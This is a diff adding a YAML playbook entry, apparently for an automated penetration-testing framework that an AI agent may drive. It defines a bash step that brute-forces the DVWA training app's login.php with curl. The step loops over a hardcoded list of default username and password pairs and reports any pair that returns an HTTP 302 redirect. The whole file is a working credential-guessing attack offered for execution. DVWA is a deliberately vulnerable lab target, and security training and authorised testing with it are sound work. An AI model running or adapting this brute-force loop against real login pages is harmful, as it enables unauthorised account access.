@@ -1,0 +1,65 @@
+id: dvwa-bruteforce
+match:
+  goal_type: [exploit]
+  asset_type: [web, app, endpoint, service]
+  prior_state:
+    - dvwa-reachable
+notes: "Brute-force login against {dvwa_base_url}/login.php using common DVWA default credentials. Reports successful credential pair on HTTP 302 redirect to index.php."
+vars:
+  - dvwa_base_url
+  - dvwa_session
+  - dvwa_security
+noise: 3
+entry: none
+reversible: true
+steps:
+  - tool: bash
+    params:
+      command: |
+        set +e
+        base_url="{dvwa_base_url}"
+        session="{dvwa_session}"
+        
+        # Common DVWA defaults
+        declare -a creds=(
+          "admin:password"
+          "admin:admin"
+          "admin:12345"
+          "admin:password123"
+          "gordonb:abc123"
+          "1337:charley"
+          "pablo:letmein"
+          "smithy:password"
+        )
+        
+        success_cred=""
+        
+        for cred in "${creds[@]}"; do
+          user="${cred%%:*}"
+          pass="${cred#*:}"
+          
+          resp=$(curl -sS -m 10 -b "PHPSESSID=$session" -c - \
+            -X POST "$base_url/login.php" \
+            -d "username=$user&password=$pass&Login=Login" \
+            -w "\nHTTP_CODE:%{http_code}" 2>/dev/null)
+          
+          http_code=$(echo "$resp" | grep "HTTP_CODE:" | cut -d: -f2)
+          
+          # Success = 302 redirect to index.php
+          if [ "$http_code" = "302" ]; then
+            success_cred="$user:$pass"
+            break
+          fi
+          
+          # Small delay between attempts
+          sleep 0.1
+        done
+        
+        if [ -n "$success_cred" ]; then
+          echo "dvwa_bruteforce=success credentials=$success_cred"
+        else
+          echo "dvwa_bruteforce=failed tested_creds=${#creds[@]}"
+        fi
+    needs_llm: false
+    timeout_seconds: 120
+    continue_on_error: true
